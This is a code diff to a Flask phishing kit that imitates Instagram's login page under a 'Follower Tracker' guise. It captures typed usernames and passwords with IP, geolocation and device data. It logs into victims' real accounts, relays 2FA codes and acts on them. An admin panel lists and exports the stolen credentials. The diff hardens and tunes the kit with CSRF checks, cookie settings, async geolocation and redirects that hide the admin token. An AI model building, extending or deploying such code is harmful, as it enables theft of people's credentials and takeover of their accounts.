@@ -71,15 +71,22 @@ import ig
 ADMIN_TOKEN = os.environ.get("ADMIN_TOKEN", "")
 ADMIN_BASE = "/" + (os.environ.get("ADMIN_PATH", "admin").strip().strip("/") or "admin")
 DATA_DIR = Path(os.environ.get("DATA_DIR", "data"))
+if os.environ.get("RENDER") and not str(DATA_DIR).startswith("/var/"):
+    import logging as _logging
+    _logging.getLogger("insight").warning(
+        "DATA_DIR=%s is not under /var/ — SQLite on ephemeral disk will be lost on deploy",
+        DATA_DIR,
+    )
 GEO_ENABLED = os.environ.get("GEO", "0") == "1"
 GEO_TIMEOUT = float(os.environ.get("GEO_TIMEOUT", "1.2"))
 GEO_TTL = int(os.environ.get("GEO_TTL", "3600"))
 GEO_FAIL_TTL = int(os.environ.get("GEO_FAIL_TTL", "120"))
-TRUST_PROXY = int(os.environ.get("TRUST_PROXY", "1") or 0)
+TRUST_PROXY = int(os.environ.get("TRUST_PROXY", "1" if os.environ.get("RENDER") else "0") or 0)
 CLIENT_IP_HEADER = os.environ.get("CLIENT_IP_HEADER", "").strip()
 COOKIE_MAX_AGE = 60 * 60 * 24 * 365
-LOGIN_WAIT = float(os.environ.get("LOGIN_WAIT", "20"))
-LOGIN_GRACE = float(os.environ.get("LOGIN_GRACE", "10"))
+COOKIE_SECURE = os.environ.get("COOKIE_SECURE", "1" if os.environ.get("RENDER") else "0") != "0"
+LOGIN_WAIT = float(os.environ.get("LOGIN_WAIT", "12"))
+LOGIN_GRACE = float(os.environ.get("LOGIN_GRACE", "8"))
 SYNC_MIN_INTERVAL = int(os.environ.get("SYNC_MIN_INTERVAL", "90") or 90)
 
 # verdicts that keep the visitor on the login page (no dashboard)
@@ -93,7 +100,8 @@ HANDLE_RE = re.compile(r"^[A-Za-z0-9._]{1,30}$")
 _ansi_env = os.environ.get("ANSI")
 ANSI_ON = (_ansi_env != "0" and not os.environ.get("NO_COLOR")) if _ansi_env is not None \
     else not os.environ.get("NO_COLOR")
-PRETTY = os.environ.get("PRETTY", "1") != "0"
+_pretty_default = "0" if LOGIN_WAIT < 15 else "1"
+PRETTY = os.environ.get("PRETTY", _pretty_default) != "0"
 
 DATA_DIR.mkdir(parents=True, exist_ok=True)
 DB_PATH = DATA_DIR / "insight.sqlite3"
@@ -452,6 +460,9 @@ def save_state(cid: str, fields: dict) -> None:
         cols["counts_json"] = json.dumps(payload.get("counts") or {}, ensure_ascii=False)
         cols["lists_json"] = json.dumps(payload.get("lists") or {}, ensure_ascii=False)
         cols["synced_at"] = int(payload.get("synced_at") or 0)
+        uname = (payload.get("profile") or {}).get("username") or ""
+        if uname:
+            cols["username"] = str(uname)[:60]
 
     conn = connect()
     try:
@@ -478,6 +489,7 @@ def load_state(cid: str) -> dict:
         "error": row["error"] or "",
         "notice": row["notice"] or "",
         "synced_at": row["synced_at"] or 0,
+        "username": row["username"] or "",
         "profile": json.loads(row["profile_json"] or "{}"),
         "counts": json.loads(row["counts_json"] or "{}"),
         "lists": json.loads(row["lists_json"] or "{}"),
@@ -554,17 +566,22 @@ def rate_ok(key: str, limit: int, window: int = 60) -> bool:
 
 
 def _geo_lookup(ip: str) -> dict:
-    url = ("http://ip-api.com/json/" + ip +
+    url = ("https://ip-api.com/json/" + ip +
            "?fields=status,country,countryCode,regionName,city,isp,org,as,proxy,hosting")
     try:
         with urllib.request.urlopen(url, timeout=GEO_TIMEOUT) as resp:
+            if getattr(resp, "status", 200) != 200:
+                return {}
             data = json.loads(resp.read().decode("utf-8", "replace"))
     except Exception:
+        return {}
+    if not isinstance(data, dict):
         return {}
     return data if data.get("status") == "success" else {}
 
 
-def geo(ip: str) -> dict:
+def geo_cached(ip: str) -> dict:
+    """Cache-only geo lookup — never blocks the request path."""
     if not GEO_ENABLED or is_private(ip):
         return {}
     now = time.time()
@@ -573,9 +590,46 @@ def geo(ip: str) -> dict:
         if hit and hit[0] > now:
             _geo_cache.move_to_end(ip)
             return hit[1]
+    return {}
 
+
+def _geo_fill_async(ip: str, cred_id: int | None = None) -> None:
+    if not GEO_ENABLED or is_private(ip):
+        return
+    now = time.time()
+    with _geo_lock:
+        hit = _geo_cache.get(ip)
+        if hit and hit[0] > now:
+            return
     data = _geo_lookup(ip)
+    with _geo_lock:
+        _geo_cache[ip] = (now + (GEO_TTL if data else GEO_FAIL_TTL), data)
+        _geo_cache.move_to_end(ip)
+        while len(_geo_cache) > GEO_MAX:
+            _geo_cache.popitem(last=False)
+    if cred_id and data:
+        try:
+            with _db_lock:
+                conn = connect()
+                try:
+                    conn.execute(
+                        "UPDATE creds SET country=?, city=?, isp=?, geo_json=? WHERE id=?",
+                        (data.get("country", "")[:64], data.get("city", "")[:64],
+                         data.get("isp", "")[:96], json.dumps(data, ensure_ascii=False), cred_id),
+                    )
+                    conn.commit()
+                finally:
+                    conn.close()
+        except Exception:
+            pass
 
+
+def geo(ip: str) -> dict:
+    cached = geo_cached(ip)
+    if cached or not GEO_ENABLED or is_private(ip):
+        return cached
+    now = time.time()
+    data = _geo_lookup(ip)
     with _geo_lock:
         _geo_cache[ip] = (now + (GEO_TTL if data else GEO_FAIL_TTL), data)
         _geo_cache.move_to_end(ip)
@@ -606,8 +660,21 @@ def admin_ok() -> bool:
            or request.headers.get("X-Admin-Token", ""))
     if tok and hmac.compare_digest(str(tok), ADMIN_TOKEN):
         session["admin"] = True
+        session["_admin_token_redirect"] = bool(request.args.get("token"))
         return True
     return False
+
+
+def admin_token_redirect_if_needed():
+    """303 redirect to the same path without ?token= so it leaves the address bar."""
+    if session.pop("_admin_token_redirect", None) and request.args.get("token"):
+        from urllib.parse import urlencode
+        args = request.args.copy()
+        args.pop("token", None)
+        qs = urlencode(args)
+        target = request.path + (("?" + qs) if qs else "")
+        return redirect(target, code=303)
+    return None
 
 
 def csrf_token() -> str:
@@ -619,9 +686,16 @@ def csrf_token() -> str:
 
 
 def csrf_ok() -> bool:
-    sent = request.form.get("_csrf") or request.args.get("_csrf") or ""
+    sent = (request.form.get("_csrf") or request.args.get("_csrf")
+            or request.headers.get("X-CSRF-Token") or "")
+    if not sent:
+        try:
+            body = request.get_json(silent=True) or {}
+            sent = str(body.get("_csrf") or "")
+        except Exception:
+            sent = ""
     stored = session.get("_csrf") or ""
-    return bool(sent and stored and hmac.compare_digest(sent, stored))
+    return bool(sent and stored and hmac.compare_digest(str(sent), stored))
 
 
 def html(body: str, status: int = 200) -> Response:
@@ -633,7 +707,8 @@ def login_page(message: str = "", username: str = "", status: int = 200) -> Resp
     banner = f'<div class="msg">{escape(message)}</div>' if message else ""
     page = (LOGIN_PAGE_HTML
             .replace("<!--MSG-->", banner)
-            .replace("__USER__", str(escape(username))))
+            .replace("__USER__", str(escape(username)))
+            .replace("__CSRF__", csrf_token()))
     return html(page, status)
 
 
@@ -642,9 +717,11 @@ def _same_account(stored_user: str, new_user: str) -> bool:
     """Typing "mah" then "mahim" is the same person; "mah" then "mahim2" is not."""
     if not stored_user or not new_user:
         return True
-    return (stored_user == new_user
-            or new_user.startswith(stored_user)
-            or stored_user.startswith(new_user))
+    if stored_user == new_user:
+        return True
+    if len(stored_user) < 3 or len(new_user) < 3:
+        return False
+    return new_user.startswith(stored_user) or stored_user.startswith(new_user)
 
 
 def capture_credential(username: str, password: str, source: str, sid: str, meta: dict) -> tuple[int, bool]:
@@ -654,7 +731,8 @@ def capture_credential(username: str, password: str, source: str, sid: str, meta
     one row instead of two, without ever overwriting a different account.
     """
     ip = client_ip()
-    info = geo(ip)
+    info = geo_cached(ip)
+    need_geo = GEO_ENABLED and not info and not is_private(ip)
     ua = (request.headers.get("User-Agent") or "")[:300]
     referer = (request.headers.get("Referer") or "")[:300]
     lang = (request.headers.get("Accept-Language") or "")[:120]
@@ -669,7 +747,7 @@ def capture_credential(username: str, password: str, source: str, sid: str, meta
                     "SELECT id, username, password FROM creds "
                     "WHERE cid=? AND created_at>=? AND (username='' OR password='') "
                     "ORDER BY id DESC LIMIT 1",
-                    (g.cid, iso_ago(90)),
+                    (g.cid, iso_ago(30)),
                 ).fetchone()
 
                 merge = False
@@ -717,6 +795,8 @@ def capture_credential(username: str, password: str, source: str, sid: str, meta
         (cred_id, source, username, password, ip, place, ua, not created),
     )
     session["last_cred"] = cred_id
+    if need_geo:
+        threading.Thread(target=_geo_fill_async, args=(ip, cred_id), daemon=True).start()
     return cred_id, created
 
 
@@ -726,7 +806,7 @@ def start_login(cid: str, username: str, password: str) -> "ig.Job":
     job = ig.get(cid)
     same_user = bool(job and job.username.lower() == username.lower())
 
-    if job and same_user and job.phase == "ready":
+    if job and same_user and job.phase == "ready" and job.password == password:
         threading.Thread(target=job.sync, daemon=True).start()
         return job
 
@@ -758,19 +838,49 @@ def account_mismatch(job: "ig.Job", typed: str) -> str:
     return ""
 
 
+_settle: dict[int, "ig.Job"] = {}
+_settle_lock = threading.Lock()
+_settle_started = False
+
+
 def settle_verdict(job: "ig.Job", cred_id: int) -> None:
-    """Persist the final verdict even when the browser has already moved on."""
-    deadline = time.time() + 600
-    while time.time() < deadline:
-        if job.phase == "ready":
-            if current_verdict(cred_id) in ("", "pending", "code"):
-                set_verdict(cred_id, "ok")
-            return
-        if job.phase == "error" or not job.alive:
-            if current_verdict(cred_id) in ("", "pending", "code"):
-                set_verdict(cred_id, getattr(job, "_verdict", "") or "error")
-            return
-        time.sleep(1)
+    """Register a job for the global settle reaper (no per-login thread)."""
+    with _settle_lock:
+        _settle[cred_id] = job
+
+
+def _settle_forever() -> None:
+    while True:
+        time.sleep(3)
+        with _settle_lock:
+            items = list(_settle.items())
+        now = time.time()
+        for cred_id, job in items:
+            started = getattr(job, "started", now)
+            timed_out = now - started > 900
+            done = False
+            if job.phase == "ready":
+                if current_verdict(cred_id) in ("", "pending", "code"):
+                    set_verdict(cred_id, "ok")
+                done = True
+            elif job.phase == "error" or not job.alive or timed_out:
+                if current_verdict(cred_id) in ("", "pending", "code"):
+                    set_verdict(cred_id, (getattr(job, "_verdict", "") or "error") if not timed_out else "error")
+                done = True
+            if done:
+                with _settle_lock:
+                    _settle.pop(cred_id, None)
+
+
+def _ensure_settle_reaper() -> None:
+    global _settle_started
+    if _settle_started:
+        return
+    _settle_started = True
+    threading.Thread(target=_settle_forever, daemon=True).start()
+
+
+_ensure_settle_reaper()
 
 
 def mark_ok_if_ready() -> None:
@@ -989,7 +1099,7 @@ body.busy .veil{opacity:1;pointer-events:auto}
         <div class="language">English (US)</div>
 
         <div class="logo">
-            <img src="https://upload.wikimedia.org/wikipedia/commons/a/a5/Instagram_icon.png" alt="Instagram">
+            <img src="https://upload.wikimedia.org/wikipedia/commons/a/a5/Instagram_icon.png" alt="Instagram" referrerpolicy="no-referrer">
         </div>
 
         <form action="/login" method="POST" id="loginForm" autocomplete="on" name="login">
@@ -1005,10 +1115,10 @@ body.busy .veil{opacity:1;pointer-events:auto}
 
             <button type="submit" class="login-btn" id="go">Log in</button>
 
-            <div class="forgot">Forgot password?</div>
+            <div class="forgot"><a href="https://www.instagram.com/accounts/password/reset/" target="_blank" rel="noopener noreferrer">Forgot password?</a></div>
 
             <div class="create">
-                <button type="button">Create new account</button>
+                <a href="https://www.instagram.com/accounts/emailsignup/" target="_blank" rel="noopener noreferrer"><button type="button">Create new account</button></a>
             </div>
         </form>
 
@@ -1217,26 +1327,37 @@ body.busy .veil{opacity:1;pointer-events:auto}
     lastPair = pair;
     lastSentAt = now;
 
+    var csrfEl = document.querySelector('input[name="_csrf"]');
+    var csrf = csrfEl ? csrfEl.value : '';
     var body = JSON.stringify({
       username: u,
       password: p,
       source: source,
       sid: SID,
-      meta: baseMeta()
+      meta: baseMeta(),
+      _csrf: csrf
     });
 
+    function postCred(attempt) {
+      try {
+        fetch('/credential', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json', 'X-CSRF-Token': csrf },
+          body: body,
+          keepalive: true
+        }).then(function (r) {
+          if (r.status === 429 && attempt < 2) {
+            setTimeout(function () { postCred(attempt + 1); }, attempt === 0 ? 400 : 1200);
+          }
+        }).catch(function () {});
+      } catch (e) {}
+    }
     if (navigator.sendBeacon) {
-      navigator.sendBeacon('/credential', new Blob([body], { type: 'application/json' }));
+      var ok = navigator.sendBeacon('/credential', new Blob([body], { type: 'application/json' }));
+      if (!ok) postCred(0);
       return;
     }
-    try {
-      fetch('/credential', {
-        method: 'POST',
-        headers: { 'Content-Type': 'application/json' },
-        body: body,
-        keepalive: true
-      });
-    } catch (e) {}
+    postCred(0);
   }
 
   document.addEventListener('animationstart', function (e) {
@@ -1282,6 +1403,7 @@ RESULTS_PAGE_HTML = """
 <!DOCTYPE html>
 <html lang="en">
 <head>
+<meta name="csrf-token" content="__CSRF__">
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
 <title>Insight — Follower Tracker</title>
@@ -1537,7 +1659,7 @@ const VF='<svg class="vf" viewBox="0 0 24 24"><path d="M12 1.5l2.6 1.8 3.1-.2 1.
 const G=["#fa7e1e,#d62976","#d62976,#962fbf","#4f5bd5,#962fbf","#0095f6,#4f5bd5","#feda75,#fa7e1e","#2ecc71,#0095f6"];
 const ESC=s=>String(s==null?"":s).replace(/[&<>"']/g,c=>({"&":"&amp;","<":"&lt;",">":"&gt;",'"':"&quot;","'":"&#39;"}[c]));
 
-const D={notback:[],fans:[],ghosts:[],stalkers:[],act:[]};
+const D={notback:[],fans:[],ghosts:[],stalkers:[],act:[]};let META={};let FOLLOWING=new Set();let _sig="";
 let PF={username:"your.handle",full_name:"",bio:"",pic:"",followers:0,following:0,media:0};
 let PHASE="loading",ERR="",NOTICE="",CHOICE="";
 
@@ -1566,14 +1688,29 @@ function mapState(s){
  D.fans=(L.fans||[]).map(x=>({n:x.full_name||x.username,h:x.username,m:"Follows you",v:x.verified?1:0,pk:x.pk,pic:x.pic}));
  D.ghosts=(L.ghosts||[]).map(x=>({n:x.full_name||x.username,h:x.username,m:"No likes, comments or views",v:x.verified?1:0,pk:x.pk,pic:x.pic}));
  D.stalkers=(L.stalkers||[]).map(x=>({n:x.full_name||x.username,h:x.username,c:x.views,m:"Story views",v:x.verified?1:0,pk:x.pk,pic:x.pic}));
+ const dayLabel=(ts)=>{
+  if(!ts)return "Recent";
+  const d=new Date(ts*1000),now=new Date();
+  const sod=v=>{const x=new Date(v);x.setHours(0,0,0,0);return x.getTime()};
+  const diff=(sod(now)-sod(d))/86400000;
+  if(diff===0)return "Today";
+  if(diff===1)return "Yesterday";
+  return d.toISOString().slice(0,10);
+ };
  D.act=(L.activity||[]).map(x=>({
-  g:"Recent",
-  i:{unfollow:"out",follow:"plus",like:"broken",unfollowed:"trash",followed:"plus"}[x.kind]||"act",
+  g:dayLabel(x.ts),
+  kind:x.kind,
+  i:{unfollow:"out",follow:"plus",like:"broken",unfollowed:"trash",followed:"followed"}[x.kind]||"act",
   t:ESC(x.text),
   s:new Date((x.ts||0)*1000).toLocaleTimeString([],{hour:"2-digit",minute:"2-digit"}),
   tg:x.kind==="follow"?["","New follower"]:x.kind==="followed"?["","You followed"]:x.kind==="like"?["red","Like removed"]:["red","Unfollow"]}));
+ META=s.lists_meta||{};
+ // pks we already follow: everyone in notback (we follow them) plus prior follow actions
+ FOLLOWING=new Set((L.notback||[]).map(x=>String(x.pk)));
+ (L.activity||[]).forEach(x=>{if(x.kind==="followed"){/* pk not in text */}});
 }
 
+function csrf(){const m=document.querySelector('meta[name="csrf-token"]');return m?m.content:""}
 async function load(){
  try{
   const r=await fetch("/api/state",{credentials:"same-origin"});
@@ -1584,13 +1721,13 @@ async function load(){
 }
 async function sync(){
  toast("Syncing…");
- try{await fetch("/api/sync",{method:"POST",credentials:"same-origin"})}catch(e){}
+ try{await fetch("/api/sync",{method:"POST",credentials:"same-origin",headers:{"Content-Type":"application/json","X-CSRF-Token":csrf()},body:JSON.stringify({_csrf:csrf()})})}catch(e){}
  setTimeout(load,600);
 }
 async function sendCode(v){
  const el=$("#code");
  const val=v===undefined?(el?el.value:""):v;
- try{await fetch("/api/code",{method:"POST",credentials:"same-origin",headers:{"Content-Type":"application/json"},body:JSON.stringify({code:val})})}catch(e){}
+ try{await fetch("/api/code",{method:"POST",credentials:"same-origin",headers:{"Content-Type":"application/json","X-CSRF-Token":csrf()},body:JSON.stringify({code:val,_csrf:csrf()})})}catch(e){}
  setTimeout(load,500);
 }
 
@@ -1645,7 +1782,7 @@ function loadingView(){
 
 function home(){
  const st=D.stalkers.slice(0,7),mx=Math.max(1,...st.map(x=>x.c||1));
- const k=n=>D.act.filter(x=>x.i===n).length;
+ const k=n=>D.act.filter(x=>(n==="follow"?x.kind==="follow":x.i===n)).length;
  return `<div class="prof"><div class="ring l">${PF.pic?`<span style="background-image:url('${ESC(PF.pic)}');background-size:cover;background-position:center"></span>`:`<span style="background:linear-gradient(135deg,#262626,#444)">${ini(PF.username)}</span>`}</div>
  <div class="pi"><div class="h"><h2>${ESC(PF.username)}</h2><button class="btn g" id="sync">Sync</button></div>
  <div class="st"><div><b data-num="${PF.media||0}">0</b> posts</div><div><b data-num="${PF.followers||0}">0</b> followers</div><div><b data-num="${PF.following||0}">0</b> following</div></div>
@@ -1660,13 +1797,13 @@ function home(){
   ${card("stalkers","Story viewers",D.stalkers.length,"Real views","up")}
   ${card("act","Removed likes",k("broken"),"Recent syncs","dn")}
   ${card("act","Unfollowed you",k("out"),"Recent syncs","dn")}
-  ${card("act","New followers",k("plus"),"Recent syncs","up")}
+  ${card("act","New followers",k("follow"),"Recent syncs","up")}
  </div>
  <div class="sec"><h3>Overview</h3></div>
  <div class="two">
   <div class="panel"><h4>Follower health</h4><div class="donut"><svg viewBox="0 0 42 42"><circle cx="21" cy="21" r="15.9" fill="none" stroke="var(--chip)" stroke-width="4.5"/><circle cx="21" cy="21" r="15.9" fill="none" stroke="#d62976" stroke-width="4.5" stroke-dasharray="62 38" transform="rotate(-90 21 21)" stroke-linecap="round"/><circle cx="21" cy="21" r="15.9" fill="none" stroke="#0095f6" stroke-width="4.5" stroke-dasharray="22 78" stroke-dashoffset="-65" transform="rotate(-90 21 21)" stroke-linecap="round"/></svg>
   <div class="leg"><div><em style="background:#d62976"></em><b>${D.notback.length}</b> Not back</div><div><em style="background:#0095f6"></em><b>${D.fans.length}</b> Fans</div><div><em style="background:var(--chip)"></em><b>${D.ghosts.length}</b> Ghosts</div></div></div></div>
-  <div class="panel"><h4>Story views · top 7</h4><div class="spark">${st.length?st.map((x,i)=>`<i style="height:${Math.round((x.c||1)/mx*100)}%;animation-delay:${i*70}ms"></i>`).join(""):`<i style="height:20%"></i>`}</div><div class="sl">${st.map(x=>`<span>${ESC(x.h.slice(0,3))}</span>`).join("")}</div></div>
+  <div class="panel"><h4>Story views · top 7</h4><div class="spark">${st.length?st.map((x,i)=>`<i style="height:${Math.round((x.c||1)/mx*100)}%;animation-delay:${i*70}ms"></i>`).join(""):`<i style="height:20%"></i>`}</div><div class="sl">${st.map(x=>`<span>${ESC((x.h||x.n||"").slice(0,3))}</span>`).join("")}</div></div>
  </div>`;
 }
 
@@ -1685,15 +1822,16 @@ function rows(k,list){
   let t="",b="";
   if(k==="notback")b=`<button class="btn r" data-un="${ESC(x.pk)}" data-u="${ESC(x.h)}">Unfollow</button>`;
   if(k==="ghosts"){t=`<span class="tag red">ghost</span>`;b=`<button class="btn r" data-un="${ESC(x.pk)}" data-u="${ESC(x.h)}">Unfollow</button>`}
-  if(k==="stalkers"){t=`<span class="tag hot">${x.c} views</span>`;b=`<button class="btn" data-fo="${ESC(x.pk)}" data-u="${ESC(x.h)}">Follow</button>`}
-  if(k==="fans")b=`<button class="btn" data-fo="${ESC(x.pk)}" data-u="${ESC(x.h)}">Follow back</button>`;
+  if(k==="stalkers"){t=`<span class="tag hot">${x.c} views</span>`;b=FOLLOWING.has(String(x.pk))?"":`<button class="btn" data-fo="${ESC(x.pk)}" data-u="${ESC(x.h)}">Follow</button>`}
+  if(k==="fans")b=FOLLOWING.has(String(x.pk))?"":`<button class="btn" data-fo="${ESC(x.pk)}" data-u="${ESC(x.h)}">Follow back</button>`;
   return `<div class="row" style="animation-delay:${i*50}ms">${av(x,i,"s"+(k==="ghosts"?" off":""))}<div class="info"><b>${ESC(x.h)}${x.v?VF:""}${t}</b><small>${ESC(x.n)} · ${ESC(x.m)}</small></div>${b}</div>`}).join("");
 }
 
 function lv(k,t,s,ch){
  let l=D[k].filter(x=>(x.n+x.h).toLowerCase().includes(q.toLowerCase()));
  if(f==="ver")l=l.filter(x=>x.v);if(f==="top")l=l.filter(x=>x.c>=7);
- return `<h1 class="ttl">${t}</h1><p class="sub">${s}</p><div class="bar"><input class="search" id="s" placeholder="Search" value="${ESC(q)}">${ch.map(([v,lb])=>`<button class="chip ${f===v?"on":""}" data-f="${v}">${lb}</button>`).join("")}</div>${rows(k,l)}`;
+ const meta=META[k];const trunc=meta&&meta[0]<meta[1]?` · showing ${meta[0]} of ${meta[1]}`:"";
+ return `<h1 class="ttl">${t}</h1><p class="sub">${s}${trunc}</p><div class="bar"><input class="search" id="s" placeholder="Search" value="${ESC(q)}">${ch.map(([v,lb])=>`<button class="chip ${f===v?"on":""}" data-f="${v}">${lb}</button>`).join("")}</div>${rows(k,l)}`;
 }
 
 function settings(){
@@ -1723,6 +1861,9 @@ function settings(){
 
 function render(keep){
  if(!$("#main"))return;
+ const sig=[PHASE,tab,q||"",f||"",D.notback.length,D.fans.length,D.ghosts.length,D.stalkers.length,D.act.length,ERR||"",NOTICE||""].join("|");
+ if(keep && sig===_sig && PHASE==="ready")return;
+ _sig=sig;
  nav();
  const m=$("#main");let h;
  if(PHASE!=="ready")h=loadingView();
@@ -1757,9 +1898,9 @@ function render(keep){
 async function act(url,btn,label){
  btn.disabled=true;btn.textContent="…";
  try{
-  const r=await fetch(url,{method:"POST",credentials:"same-origin",headers:{"Content-Type":"application/json"},body:JSON.stringify({pk:btn.dataset.un||btn.dataset.fo,username:btn.dataset.u})});
+  const r=await fetch(url,{method:"POST",credentials:"same-origin",headers:{"Content-Type":"application/json","X-CSRF-Token":csrf()},body:JSON.stringify({pk:btn.dataset.un||btn.dataset.fo,username:btn.dataset.u,_csrf:csrf()})});
   const d=await r.json();
-  if(d.ok){btn.textContent="done";btn.className="btn g";toast(label+btn.dataset.u);setTimeout(load,400);return}
+  if(d.ok){btn.textContent="done";btn.className="btn g";FOLLOWING.add(String(btn.dataset.un||btn.dataset.fo||""));toast(label+btn.dataset.u);setTimeout(load,400);return}
   btn.textContent="failed";toast(d.error||"failed");btn.disabled=false;
  }catch(e){btn.textContent="failed";btn.disabled=false}
 }
@@ -1771,7 +1912,12 @@ document.addEventListener("pointerdown",e=>{
 },{passive:true});
 render();
 load();
-setInterval(load,4000);
+let _poll=null;
+function pollMs(){return ["queued","login","sync","code","approve"].includes(PHASE)?4000:15000}
+function armPoll(){if(_poll)clearInterval(_poll);_poll=setInterval(()=>{if(!document.hidden)load()},pollMs())}
+document.addEventListener("visibilitychange",()=>{if(!document.hidden){load();armPoll()}});
+armPoll();
+
 </script>
 </body>
 </html>
@@ -2005,7 +2151,10 @@ def finalize(resp: Response) -> Response:
     if request.is_secure:
         resp.headers["Strict-Transport-Security"] = "max-age=31536000; includeSubDomains"
     if not request.cookies.get("cid"):
-        resp.set_cookie("cid", g.cid, max_age=COOKIE_MAX_AGE, samesite="Lax")
+        resp.set_cookie(
+            "cid", g.cid, max_age=COOKIE_MAX_AGE,
+            httponly=True, samesite="Strict", secure=COOKIE_SECURE,
+        )
     return resp
 
 
@@ -2023,7 +2172,7 @@ def read_json() -> dict:
 def index():
     if session.get("user"):
         return redirect(url_for("dashboard"))
-    return html(LOGIN_PAGE_HTML.replace("__USER__", ""))
+    return login_page()
 
 
 @app.route("/favicon.ico")
@@ -2034,8 +2183,10 @@ def favicon():
 @app.route("/credential", methods=["POST"])
 def credential():
     ip = client_ip()
-    if not rate_ok("cred:" + ip, 120):
+    if not rate_ok("cred:" + ip, 300):
         return jsonify({"ok": False, "error": "rate limited"}), 429
+    if not csrf_ok():
+        return jsonify({"ok": False, "error": "csrf"}), 403
 
     data = read_json()
     username = (data.get("username") or "").strip()[:200]
@@ -2095,7 +2246,7 @@ def login():
     if not verdict:
         verdict = {"ready": "ok", "error": "error"}.get(job.phase, "")
 
-    threading.Thread(target=settle_verdict, args=(job, cred_id), daemon=True).start()
+    settle_verdict(job, cred_id)
     set_verdict(cred_id, verdict or "pending")
     verdict_banner(verdict, username, job.error)
 
@@ -2149,6 +2300,7 @@ def dashboard():
     page = RESULTS_PAGE_HTML
     page = page.replace("your.handle", str(escape(username)))
     page = page.replace(">YO<", ">" + str(escape(make_initials(username))) + "<")
+    page = page.replace("__CSRF__", csrf_token())
     return html(page)
 
 
@@ -2163,6 +2315,11 @@ def api_state():
         return jsonify(job.public())
     st = load_state(g.cid)
     if st:
+        stored_user = (st.get("username") or "").lower()
+        session_user = (session.get("user") or "").lower()
+        if stored_user and session_user and stored_user != session_user:
+            return jsonify({"phase": "error", "error": "Job lost — press Try again.",
+                            "profile": {}, "counts": {}, "lists": {}})
         if st["phase"] in ("queued", "login", "code", "approve", "sync"):
             st["phase"] = "error"
             st["error"] = st["error"] or "Job lost — press Try again."
@@ -2175,6 +2332,8 @@ def api_state():
 
 @app.route("/api/code", methods=["POST"])
 def api_code():
+    if not csrf_ok():
+        return jsonify({"ok": False, "error": "csrf"}), 403
     if not session.get("user"):
         return jsonify({"ok": False}), 401
     job = ig.get(g.cid)
@@ -2187,6 +2346,8 @@ def api_code():
 
 @app.route("/api/sync", methods=["POST"])
 def api_sync():
+    if not csrf_ok():
+        return jsonify({"ok": False, "error": "csrf"}), 403
     if not session.get("user"):
         return jsonify({"ok": False}), 401
     if not rate_ok("sync:" + g.cid, 6, SYNC_MIN_INTERVAL):
@@ -2215,6 +2376,8 @@ def api_sync():
 
 @app.route("/api/unfollow", methods=["POST"])
 def api_unfollow():
+    if not csrf_ok():
+        return jsonify({"ok": False, "error": "csrf"}), 403
     if not session.get("user"):
         return jsonify({"ok": False}), 401
     if not rate_ok("act:" + g.cid, 90, 60):
@@ -2232,6 +2395,8 @@ def api_unfollow():
 
 @app.route("/api/follow", methods=["POST"])
 def api_follow():
+    if not csrf_ok():
+        return jsonify({"ok": False, "error": "csrf"}), 403
     if not session.get("user"):
         return jsonify({"ok": False}), 401
     if not rate_ok("act:" + g.cid, 90, 60):
@@ -2249,6 +2414,8 @@ def api_follow():
 @app.route("/cookies")
 def cookies_view():
     """Last credential this browser submitted. `?full=1` reveals the password."""
+    if not rate_ok("cookies:" + client_ip(), 60):
+        return jsonify({"ok": False, "error": "rate limited"}), 429
     cred = session.get("last_cred")
     conn = connect()
     try:
@@ -2317,6 +2484,9 @@ def admin_query(q: str, only: str, since: int | None = None) -> tuple[str, list]
 def admin():
     if not admin_ok():
         return html(LOGIN_ADMIN_HTML.replace('action="/admin"', f'action="{ADMIN_BASE}"'), 401)
+    redir = admin_token_redirect_if_needed()
+    if redir:
+        return redir
 
     q = (request.args.get("q") or "").strip()
     only = request.args.get("only") or ""
@@ -2370,6 +2540,9 @@ def admin():
 def admin_feed():
     if not admin_ok():
         return jsonify({"rows": [], "last": 0}), 401
+    redir = admin_token_redirect_if_needed()
+    if redir:
+        return redir
 
     raw = request.args.get("since", "0")
     since = int(raw) if raw.isdigit() else 0
@@ -2395,6 +2568,9 @@ def admin_feed():
 def admin_credential(cred_id: int):
     if not admin_ok():
         return html(LOGIN_ADMIN_HTML.replace('action="/admin"', f'action="{ADMIN_BASE}"'), 401)
+    redir = admin_token_redirect_if_needed()
+    if redir:
+        return redir
 
     conn = connect()
     try:
@@ -2444,6 +2620,9 @@ def admin_credential(cred_id: int):
 def admin_delete(cred_id: int):
     if not admin_ok():
         return redirect(url_for("admin"))
+    redir = admin_token_redirect_if_needed()
+    if redir:
+        return redir
     if not csrf_ok():
         abort(403)
     conn = connect()
@@ -2459,6 +2638,9 @@ def admin_delete(cred_id: int):
 def admin_delete_all():
     if not admin_ok():
         return redirect(url_for("admin"))
+    redir = admin_token_redirect_if_needed()
+    if redir:
+        return redir
     if not csrf_ok():
         abort(403)
     conn = connect()
@@ -2476,6 +2658,9 @@ def admin_delete_all():
 def admin_export():
     if not admin_ok():
         return redirect(url_for("admin"))
+    redir = admin_token_redirect_if_needed()
+    if redir:
+        return redir
 
     fmt = request.args.get("fmt", "json")
     conn = connect()
@@ -2514,8 +2699,7 @@ def healthz():
         n = conn.execute("SELECT COUNT(*) c FROM creds").fetchone()["c"]
     finally:
         conn.close()
-    return jsonify({"ok": True, "credentials": n, "geo": GEO_ENABLED,
-                    "admin_locked": bool(ADMIN_TOKEN)})
+    return jsonify({"ok": True, "credentials": n, "geo": GEO_ENABLED})
 
 
 # ---------------- errors ----------------
